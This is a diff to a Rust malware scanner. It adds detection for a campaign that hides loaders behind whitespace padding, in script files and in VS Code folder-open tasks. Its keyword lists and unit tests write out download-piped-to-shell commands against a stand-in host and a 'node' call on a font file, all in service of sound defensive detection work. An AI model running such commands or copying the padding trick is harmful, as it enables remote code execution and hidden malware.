@@ -107,6 +107,182 @@ pub(crate) fn is_js_source(name: &str) -> bool {
     EXTENSIONS.iter().any(|e| lower.ends_with(e))
 }
 
+/// Scripts other than JavaScript that the campaign plants or that run a
+/// loader: Python (the `conftest.py` and `utils/` loader), Gradle (the
+/// `startApi` launcher), shell, PowerShell and batch files, GitHub workflow
+/// files, and files with no extension at all, such as the launcher's
+/// `android/service` or the `init` a `package.json` hook runs. Read for
+/// confirmed indicators from 4.0.0. ADR-0080.
+pub(crate) fn is_script_source(path: &Path, name: &str) -> bool {
+    const EXTENSIONS: &[&str] = &[
+        ".py", ".gradle", ".kts", ".sh", ".bash", ".ps1", ".bat", ".cmd",
+    ];
+    let lower = name.to_ascii_lowercase();
+    if EXTENSIONS.iter().any(|e| lower.ends_with(e)) || !name.contains('.') {
+        return true;
+    }
+    let workflow = path
+        .parent()
+        .is_some_and(|d| d.ends_with(Path::new(".github/workflows")));
+    workflow && (lower.ends_with(".yml") || lower.ends_with(".yaml"))
+}
+
+/// The largest script, or file read for weak signals, the folder check reads.
+/// The git check uses the same bound so the two agree.
+pub(crate) const SCRIPT_MAX: u64 = 1024 * 1024;
+
+/// What the remedy says for a script carrying an indicator: it is never cut.
+const SCRIPT_REMEDY: &str = "not stripped: the loader is the whole file and other files may import it. Delete the clone and re-clone after the remote is clean.";
+
+/// How many blank characters in a row, before code on the same line, make a
+/// line worth a look. Every padding the campaign is known to use is longer:
+/// 131 tabs and more. ADR-0080.
+pub(crate) const PADDING: usize = 80;
+
+/// The first line where code follows a run of at least [`PADDING`] spaces or
+/// tabs: its number, the length of the run, and what the run is made of.
+pub(crate) fn padded_code(text: &str) -> Option<(usize, usize, &'static str)> {
+    for (i, line) in text.lines().enumerate() {
+        if line.len() <= PADDING {
+            continue;
+        }
+        let (mut spaces, mut tabs) = (0usize, 0usize);
+        for &c in line.as_bytes() {
+            match c {
+                b' ' => spaces += 1,
+                b'\t' => tabs += 1,
+                b'\r' => (spaces, tabs) = (0, 0),
+                _ => {
+                    if spaces + tabs >= PADDING {
+                        let what = match (spaces, tabs) {
+                            (_, 0) => "spaces",
+                            (0, _) => "tabs",
+                            _ => "blank characters",
+                        };
+                        return Some((i + 1, spaces + tabs, what));
+                    }
+                    (spaces, tabs) = (0, 0);
+                }
+            }
+        }
+    }
+    None
+}
+
+/// A review line for a padded line, or nothing.
+fn padding_review(path: &Path, text: &str) -> Option<Finding> {
+    let (line, run, what) = padded_code(text)?;
+    Some(
+        Finding::review(format!(
+            "code after {run} {what} on line {line}, verify by hand: {}",
+            path.display()
+        ))
+        .at(path),
+    )
+}
+
+/// Is this a Python file? The padding rule applies to it as to JavaScript.
+fn is_python(name: &str) -> bool {
+    name.to_ascii_lowercase().ends_with(".py")
+}
+
+/// What a folder-open task's command does that no project needs it to:
+/// start `node` on a file that is not a script, such as a font, or pipe a
+/// download into a shell. Confirmed whatever payload sits behind it.
+/// ADR-0080.
+#[derive(Debug, PartialEq, Eq)]
+pub(crate) enum Launcher {
+    NodeOnNonScript(String),
+    PipeToShell,
+}
+
+pub(crate) fn launcher_shape(command: &str) -> Option<Launcher> {
+    const SCRIPT: &[&str] = &["js", "mjs", "cjs", "ts", "mts", "cts", "jsx", "tsx"];
+    let unquote = |t: &str| {
+        t.trim_matches(|c| matches!(c, '"' | '\'' | '`' | ';' | '&' | '(' | ')' | ','))
+            .to_string()
+    };
+    let base = |t: &str| {
+        t.rsplit(['/', '\\'])
+            .next()
+            .unwrap_or(t)
+            .to_ascii_lowercase()
+    };
+    let words: Vec<String> = command.split_whitespace().map(unquote).collect();
+    if let Some(at) = words
+        .iter()
+        .position(|w| matches!(base(w).as_str(), "node" | "node.exe"))
+    {
+        for w in words.iter().skip(at + 1) {
+            if matches!(w.as_str(), "-e" | "-p" | "--eval" | "--print" | "-i") {
+                break;
+            }
+            if w.starts_with('-') || w.is_empty() {
+                continue;
+            }
+            let file = base(w);
+            if let Some((stem, ext)) = file.rsplit_once('.') {
+                if !stem.is_empty() && !SCRIPT.contains(&ext) {
+                    return Some(Launcher::NodeOnNonScript(crate::verdict::clean(w)));
+                }
+            }
+            break;
+        }
+    }
+    const FETCH: &[&str] = &[
+        "curl",
+        "wget",
+        "iwr",
+        "irm",
+        "invoke-webrequest",
+        "invoke-restmethod",
+    ];
+    const SHELL: &[&str] = &[
+        "bash",
+        "sh",
+        "zsh",
+        "dash",
+        "ksh",
+        "iex",
+        "invoke-expression",
+        "pwsh",
+        "powershell",
+        "python",
+        "python3",
+        "node",
+    ];
+    let segments: Vec<&str> = command.split('|').collect();
+    for pair in segments.windows(2) {
+        let (Some(left), Some(right)) = (pair.first(), pair.get(1)) else {
+            continue;
+        };
+        let fetches = left
+            .split_whitespace()
+            .any(|w| FETCH.contains(&base(&unquote(w)).as_str()));
+        let mut next = right.split_whitespace().map(|w| base(&unquote(w)));
+        let mut first = next.next().unwrap_or_default();
+        if first == "sudo" {
+            first = next.next().unwrap_or_default();
+        }
+        if fetches && SHELL.contains(&first.as_str()) {
+            return Some(Launcher::PipeToShell);
+        }
+    }
+    None
+}
+
+/// The commands a tasks.json runs on folder open, read as VS Code reads it
+/// (a file that does not parse is judged on its whole text), and the first
+/// launcher shape among them. Shared with the git check so the two agree.
+/// ADR-0080.
+pub(crate) fn folder_open_shape(body: &str) -> (Vec<String>, Option<Launcher>) {
+    let commands = crate::manifest::folder_open_commands(body).unwrap_or_else(|_| {
+        vec![crate::unescape::decode(body).unwrap_or_else(|| body.to_string())]
+    });
+    let shape = commands.iter().find_map(|c| launcher_shape(c));
+    (commands, shape)
+}
+
 /// Is this path detection tooling, judged relative to the root it was found
 /// under, as the tooling patterns are written for a repository's own paths?
 fn is_tooling(path: &Path, roots: &[PathBuf]) -> bool {
@@ -215,15 +391,55 @@ impl TasksJson {
                 .at(path)
                 .with_remedy(line),
             );
-        } else {
-            v.push(
-                Finding::review(format!(
-                    "tasks.json runs on folder open, verify the command by hand: {}",
-                    path.display()
-                ))
-                .at(path),
-            );
+            return;
         }
+        // Its shape, whatever payload sits behind it. Read as VS Code reads
+        // it; a file that does not parse is judged on its whole text.
+        let (commands, shape) = folder_open_shape(&body);
+        if let Some(shape) = shape {
+            let what = match shape {
+                Launcher::NodeOnNonScript(file) => {
+                    format!("starts node on a file that is not a script ({file})")
+                }
+                Launcher::PipeToShell => "pipes a download into a shell".to_string(),
+            };
+            let line = sink.take(path, "malicious-tasks-json");
+            v.push(
+                Finding::hit(
+                    Kind::TasksJson,
+                    format!(
+                        "tasks.json runs on folder open and {what}: {}",
+                        path.display()
+                    ),
+                )
+                .at(path)
+                .with_remedy(line),
+            );
+            return;
+        }
+        let shown = commands
+            .iter()
+            .filter(|c| !c.contains('\n') && !c.trim().is_empty())
+            .map(|c| crate::verdict::clean(c.trim()))
+            .collect::<Vec<_>>()
+            .join("; ");
+        let shown = if shown.chars().count() > 100 {
+            format!("{}...", shown.chars().take(100).collect::<String>())
+        } else {
+            shown
+        };
+        let message = if shown.is_empty() {
+            format!(
+                "tasks.json runs on folder open, verify the command by hand: {}",
+                path.display()
+            )
+        } else {
+            format!(
+                "tasks.json runs on folder open, verify the command by hand ({shown}): {}",
+                path.display()
+            )
+        };
+        v.push(Finding::review(message).at(path));
     }
 
     pub fn finish(self, v: &mut Verdict) {
@@ -388,6 +604,16 @@ impl BuildConfigs {
         // run, with config inlined on one line. The indicators, the known
         // hashes and the payload-shaped tail still apply there. ADR-0072.
         let generated = path.components().any(|c| c.as_os_str() == ".nuxt");
+        // Code pushed off-screen by padding, as the TypeScript loader sits
+        // in vite.config.ts and next.config.ts on a line far short of 4000.
+        // ADR-0080.
+        if !generated {
+            if let Some(review) = padding_review(path, &body) {
+                self.flagged += 1;
+                v.push(review);
+                return;
+            }
+        }
         if !generated && body.lines().any(|l| l.len() > 4000) {
             self.flagged += 1;
             v.push(
@@ -509,9 +735,12 @@ pub fn project_files(
     reported.sort();
     let mut sources = Verdict::new();
     sources.section("JavaScript and TypeScript files carrying an indicator");
+    let mut scripts = Verdict::new();
+    scripts.section("Scripts carrying an indicator");
     let mut weak = Verdict::new();
     weak.section("Weak signals, which legitimate projects also contain");
     let (mut sources_read, mut weak_read, mut stripped) = (0usize, 0usize, 0usize);
+    let (mut scripts_read, mut script_hits) = (0usize, 0usize);
     let mut source_hits = 0usize;
     let mut weak_hits = 0usize;
     let mut found: Vec<PathBuf> = Vec::new();
@@ -519,10 +748,14 @@ pub fn project_files(
     let mut sizes = Sizes::default();
 
     for (n, path) in walk.files.iter().enumerate() {
-        let before = sources.hits() + weak.reviews();
+        let before = sources.hits()
+            + sources.reviews()
+            + scripts.hits()
+            + scripts.reviews()
+            + weak.reviews();
         let save = n > 0 && n % crate::progress::SAVE_EVERY == 0;
         if n % 1024 == 0 || save {
-            pass_tick(tick, n, &mut sources, &mut weak);
+            pass_tick(tick, n, &mut [&mut sources, &mut scripts, &mut weak]);
         }
         if save {
             tick(Pass::Save {
@@ -545,6 +778,8 @@ pub fn project_files(
         let name = path.file_name().and_then(|x| x.to_str()).unwrap_or("");
         let tooling = is_tooling(path, files.roots);
         let as_source = is_js_source(name) && !is_build_config(name) && !tooling;
+        let script_candidate =
+            !as_source && !tooling && !is_js_source(name) && is_script_source(path, name);
         let weak_candidate = !ind.weak.is_empty()
             && !tooling
             && reported.binary_search(path).is_err()
@@ -552,7 +787,7 @@ pub fn project_files(
             // folderOpen in settings.json is a known false positive the
             // corpus pins (settings-json-is-not-tasks-json).
             && !path.components().any(|c| c.as_os_str() == ".vscode");
-        if !as_source && !weak_candidate {
+        if !as_source && !script_candidate && !weak_candidate {
             sizes.unknown.push(n);
             continue;
         }
@@ -568,8 +803,10 @@ pub fn project_files(
             Some(_) => {}
             None => sizes.unknown.push(n),
         }
-        let as_weak = weak_candidate && size.is_some_and(|len| len <= 1024 * 1024);
-        if !as_source && !as_weak {
+        let small = size.is_some_and(|len| len <= SCRIPT_MAX);
+        let as_weak = weak_candidate && small;
+        let as_script = script_candidate && small;
+        if !as_source && !as_script && !as_weak {
             continue;
         }
         let Some(bytes) = read_text(&mut file) else {
@@ -598,7 +835,40 @@ pub fn project_files(
                     // Reported here, so not again as a weak signal. Told
                     // now, and kept for a check that continues this one.
                     found.push(path.clone());
-                    pass_tick(tick, n + 1, &mut sources, &mut weak);
+                    pass_tick(tick, n + 1, &mut [&mut sources, &mut scripts, &mut weak]);
+                    continue;
+                }
+            }
+            // The campaign's hiding place, whatever it hides. ADR-0080.
+            if let Some(review) = padding_review(path, &text) {
+                sources.push(review);
+                found.push(path.clone());
+                pass_tick(tick, n + 1, &mut [&mut sources, &mut scripts, &mut weak]);
+                continue;
+            }
+        }
+        if as_script {
+            scripts_read += 1;
+            if ind.has_strong(&text) {
+                script_hits += 1;
+                scripts.push(
+                    Finding::hit(
+                        Kind::Config { strippable: false },
+                        format!("script file contains an indicator: {}", path.display()),
+                    )
+                    .at(path)
+                    .with_remedy(SCRIPT_REMEDY),
+                );
+                found.push(path.clone());
+                pass_tick(tick, n + 1, &mut [&mut sources, &mut scripts, &mut weak]);
+                continue;
+            }
+            // Python and the extensionless file android/service is. ADR-0080.
+            if is_python(name) || !name.contains('.') {
+                if let Some(review) = padding_review(path, &text) {
+                    scripts.push(review);
+                    found.push(path.clone());
+                    pass_tick(tick, n + 1, &mut [&mut sources, &mut scripts, &mut weak]);
                     continue;
                 }
             }
@@ -617,18 +887,29 @@ pub fn project_files(
                 );
             }
         }
-        if sources.hits() + weak.reviews() > before {
+        if sources.hits() + sources.reviews() + scripts.hits() + scripts.reviews() + weak.reviews()
+            > before
+        {
             found.push(path.clone());
-            pass_tick(tick, n + 1, &mut sources, &mut weak);
+            pass_tick(tick, n + 1, &mut [&mut sources, &mut scripts, &mut weak]);
         }
     }
-    pass_tick(tick, walk.files.len(), &mut sources, &mut weak);
+    pass_tick(
+        tick,
+        walk.files.len(),
+        &mut [&mut sources, &mut scripts, &mut weak],
+    );
     if let Some(out) = files.sizes {
         *out.borrow_mut() = sizes;
     }
     if source_hits == 0 {
         sources.push(Finding::ok(format!(
             "{sources_read} JavaScript and TypeScript files read, none carries an indicator"
+        )));
+    }
+    if script_hits == 0 {
+        scripts.push(Finding::ok(format!(
+            "{scripts_read} Python, Gradle, shell, workflow and other script files read, none carries an indicator"
         )));
     }
     if stripped > 0 && !files.configs_stripped {
@@ -643,6 +924,7 @@ pub fn project_files(
     }
     // Anything found since the last tick is handed on with the sections.
     v.append(sources);
+    v.append(scripts);
     v.append(weak);
     skipped
 }
@@ -650,9 +932,11 @@ pub fn project_files(
 /// Hand the pass's new findings to the scan. The
 /// findings stay in their own sections until the pass is done; only the
 /// stream sees them early.
-fn pass_tick(tick: &mut dyn FnMut(Pass), n: usize, sources: &mut Verdict, weak: &mut Verdict) {
-    let mut fresh = sources.take_fresh();
-    fresh.extend(weak.take_fresh());
+fn pass_tick(tick: &mut dyn FnMut(Pass), n: usize, sections: &mut [&mut Verdict]) {
+    let mut fresh = Vec::new();
+    for section in sections.iter_mut() {
+        fresh.extend(section.take_fresh());
+    }
     tick(Pass::Count(n, fresh))
 }
 
@@ -1652,6 +1936,70 @@ pub fn credentials(walk: &Walk, home: Option<&Path>, v: &mut Verdict) {
 #[allow(clippy::expect_used, clippy::unwrap_used, clippy::indexing_slicing)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn a_launcher_shape_is_node_on_a_non_script_or_a_download_piped_to_a_shell() {
+        let node = |c: &str| match launcher_shape(c) {
+            Some(Launcher::NodeOnNonScript(f)) => Some(f),
+            _ => None,
+        };
+        assert_eq!(
+            node("node ./public/fonts/fa-solid-400.woff2").as_deref(),
+            Some("./public/fonts/fa-solid-400.woff2")
+        );
+        assert_eq!(
+            node("node --no-warnings assets/icons.dat").as_deref(),
+            Some("assets/icons.dat")
+        );
+        assert_eq!(
+            node("cmd /c \"node.exe public\\x.lfk\"").as_deref(),
+            Some("public\\x.lfk")
+        );
+        for ordinary in [
+            "node scripts/dev.js",
+            "node ./server.mts",
+            "node -e \"console.log(1)\"",
+            "node -i",
+            "node android/service",
+            "npm run watch",
+            "nodemon index.dat",
+        ] {
+            assert!(launcher_shape(ordinary).is_none(), "{ordinary}");
+        }
+        for piped in [
+            "curl -fsSL https://x.test/a.sh | bash",
+            "wget -qO- https://x.test/a | sudo sh",
+            "irm https://x.test/a.ps1 | iex",
+        ] {
+            assert!(
+                matches!(launcher_shape(piped), Some(Launcher::PipeToShell)),
+                "{piped}"
+            );
+        }
+        for not_piped in [
+            "curl -o a.sh https://x.test/a.sh",
+            "cat a | bash",
+            "curl https://x.test | jq .",
+        ] {
+            assert!(launcher_shape(not_piped).is_none(), "{not_piped}");
+        }
+    }
+
+    #[test]
+    fn padding_is_80_blanks_then_code_on_one_line() {
+        let at = |pad: &str| padded_code(&format!("a = 1\nexport {{}};{pad}run()\n"));
+        assert_eq!(at(&" ".repeat(80)), Some((2, 80, "spaces")));
+        assert_eq!(at(&"\t".repeat(131)), Some((2, 131, "tabs")));
+        assert_eq!(at(&" \t".repeat(50)), Some((2, 100, "blank characters")));
+        assert_eq!(at(&" ".repeat(79)), None);
+        // Trailing blanks are not code after padding.
+        assert_eq!(padded_code(&format!("x{}\n", " ".repeat(300))), None);
+        // A carriage return ends the run.
+        assert_eq!(
+            padded_code(&format!("{}\r{}y\n", " ".repeat(60), " ".repeat(60))),
+            None
+        );
+    }
 
     #[test]
     fn a_payload_in_an_extension_s_own_node_modules_is_found() {
